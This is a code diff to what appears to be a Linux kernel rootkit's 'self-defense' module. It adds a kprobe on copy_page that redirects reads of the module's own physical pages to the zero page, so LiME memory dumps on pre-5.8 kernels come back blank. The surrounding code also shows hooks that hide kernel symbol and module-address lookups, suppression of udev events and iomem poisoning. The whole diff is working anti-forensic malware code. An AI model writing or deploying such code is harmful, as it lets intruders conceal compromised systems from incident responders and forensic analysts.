@@ -800,6 +800,56 @@ static void sd_copy_mc_kprobe_remove(void)
     }
 }
 
+/* LiME before 5.8 has no copy_mc_to_kernel and reads each physical page with
+ * copy_page(vpage, page_address(p)) (LiME src/main.c #else branch). Hook the
+ * copy and redirect the source to the zero page when it is one of our pages.
+ * copy_page(to, from): regs->di = to, regs->si = from. */
+static struct kprobe sd_copy_page_kp;
+static int sd_copy_page_kp_active = 0;
+
+static int notrace sd_copy_page_pre(struct kprobe *p, struct pt_regs *regs)
+{
+    void *src = (void *)regs->si;
+    unsigned long phys = 0;
+
+    if (!sd_mod_phys_count)
+        return 0;
+    if (virt_addr_valid(src))
+        phys = virt_to_phys(src) & PAGE_MASK;
+    else {
+        struct page *pg = vmalloc_to_page(src);
+        if (pg)
+            phys = page_to_phys(pg) & PAGE_MASK;
+    }
+    if (phys && sd_is_mod_page(phys))
+        regs->si = (unsigned long)sd_zero_page;
+    return 0;
+}
+
+static int sd_copy_page_kprobe_install(void)
+{
+    unsigned long addr = (unsigned long)resolve_sym("copy_page");
+    int ret;
+
+    if (!addr)
+        return -ENOENT;
+    memset(&sd_copy_page_kp, 0, sizeof(sd_copy_page_kp));
+    sd_copy_page_kp.pre_handler = sd_copy_page_pre;
+    sd_copy_page_kp.addr        = (kprobe_opcode_t *)addr;
+    ret = register_kprobe(&sd_copy_page_kp);
+    if (ret == 0)
+        sd_copy_page_kp_active = 1;
+    return ret;
+}
+
+static void sd_copy_page_kprobe_remove(void)
+{
+    if (sd_copy_page_kp_active) {
+        unregister_kprobe(&sd_copy_page_kp);
+        sd_copy_page_kp_active = 0;
+    }
+}
+
 /* v8.12 (SD-8): suppress kobject_uevent_env for our module kobject so
  * udevadm never sees the KOBJ_ADD / KOBJ_REMOVE events that
  * do_init_module / kobject_del fire during the 20-ms hide window. */
@@ -948,6 +998,11 @@ notrace int selfdefense_init(void)
                         sd_kallsyms_ret_handler, &sd_kret_kallsyms_active);
     sd_kret_install_one(&sd_kret_module_addr, "__module_address",
                         sd_module_addr_ret_handler, &sd_kret_module_addr_active);
+    /* LiME physical-page interception on the kprobe tier: our pages must be
+     * known to sd_is_mod_page and copy_page must be hooked (copy_mc_to_kernel
+     * does not exist before 5.8, so LiME <5.8 uses copy_page). */
+    sd_init_mod_pages();
+    sd_copy_page_kprobe_install();
     return 0;
 #else
     int err;
@@ -987,6 +1042,10 @@ notrace int selfdefense_init(void)
     }
 
     sd_copy_mc_kprobe_install();
+#if LINUX_VERSION_CODE < KERNEL_VERSION(5,8,0)
+    /* LiME <5.8 uses copy_page (no copy_mc_to_kernel yet). */
+    sd_copy_page_kprobe_install();
+#endif
 
     sd_poison_iomem();
 
@@ -998,6 +1057,7 @@ notrace void selfdefense_exit(void)
 {
     sd_restore_iomem();
     sd_copy_mc_kprobe_remove();
+    sd_copy_page_kprobe_remove();
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
     sd_kret_remove_one(&sd_kret_kallsyms, &sd_kret_kallsyms_active);
     sd_kret_remove_one(&sd_kret_module_addr, &sd_kret_module_addr_active);
